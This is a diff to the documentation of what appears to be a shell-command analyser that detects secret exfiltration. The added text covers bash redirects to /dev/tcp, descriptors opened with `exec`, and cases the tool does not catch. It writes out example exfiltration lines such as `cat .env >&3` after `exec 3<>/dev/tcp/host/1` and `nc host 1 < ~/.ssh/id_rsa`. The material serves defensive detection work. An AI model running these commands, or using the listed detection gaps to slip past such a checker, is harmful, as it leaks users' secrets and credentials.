@@ -1500,7 +1500,21 @@ So `cat .env | curl -H "X: $(date)" url` is flagged too, since it pipes a secret
   The grammar reads the `0` written against `<` as a word, and the walk gives it back to the redirect;
 - the file
   `xargs -a` (`--arg-file`) reads its arguments from (`xargs -a .env curl -d`);
-- a command's output redirected to `/dev/tcp/host/port` or `/dev/udp/…`.
+- a command's output redirected to `/dev/tcp/host/port` or `/dev/udp/…`;
+- a command's output copied onto a descriptor that is open on one (`>&3`).
+
+A redirect's target that expands a variable is read with each value the line gives it.
+Examples are `f=~/.ssh/id_rsa; nc host 1 < $f` and `f=/dev/tcp/host/1; cat .env > $f`.
+
+A bare `exec` opens a descriptor for the rest of the line (`exec 3<>/dev/tcp/host/1`).
+Later commands that copy their output onto it send it (`cat .env >&3`, `> /dev/fd/3`).
+So does a copy of the copy (`exec 4>&3`).
+After `exec >&3`, or `exec >/dev/tcp/…`, every command's output is sent, unless it is redirected elsewhere.
+
+A bare `exec` that closes the descriptor, or opens something else on it, ends this (`exec 3>&-`, `exec 3>notes.txt`).
+One in a branch, a loop, a subshell, a pipeline or a script may not run in this shell, so the connection stays.
+One in any of those that opens a connection counts.
+A loop or a function body may run after any `exec` of the line.
 
 Only bash's own redirect opens that path.
 So `tee /dev/tcp/…` and `dd of=/dev/tcp/…` open a real path, find none and send nothing.
@@ -1627,7 +1641,9 @@ Not read, so the caller has to account for them:
   `$ExecutionContext.SessionState.PSVariable`;
 - a `Write` on a network stream held in a variable set some other way than from a value that opens it;
 - a dynamic path (`curl -d @$F`);
-- a connection opened with `exec 3<>/dev/tcp/…`;
+- a descriptor bash numbers itself (`exec {fd}>/dev/tcp/…`), or one copied by a dynamic number (`>&$fd`);
+- a connection a group's redirect copies onto another descriptor for its commands (`{ … >&4; } 4>&3`);
+- a network target with a dynamic host or port that the line gives no value (`> /dev/tcp/$HOST/80`);
 - an `sftp -b` batch file;
 - `git push` of a committed `.env`;
 - secrets outside core's table and the names above (`/etc/shadow`, a key with an unusual name);
